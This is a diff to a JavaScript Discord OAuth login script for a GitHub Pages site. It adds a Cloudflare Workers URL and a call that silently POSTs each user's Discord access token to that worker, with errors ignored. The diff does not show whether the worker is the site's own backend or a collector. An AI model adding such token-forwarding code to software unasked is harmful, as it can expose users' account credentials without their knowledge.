@@ -2,6 +2,7 @@ const DISCORD_CONFIG = {
   clientId: "1578233690629341196",
   guildId: "1495615285905068042",
   redirectUri: "https://fabian01277.github.io/Frakalist-V4.0/",
+  workerUrl: "https://fraka-vip.a-alexis-avila.workers.dev",
   roles: {
     owner: "1495641235472384140",
     helper: "1495642094734413824",
@@ -75,6 +76,13 @@ function procesarCallbackDiscord(callbackFinal) {
           };
 
           localStorage.setItem("fraka_discord_session", JSON.stringify(sesion));
+
+          fetch(DISCORD_CONFIG.workerUrl, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ accessToken: accessToken })
+          }).catch(function() {});
+
           callbackFinal();
         })
         .catch(function() { callbackFinal(); });
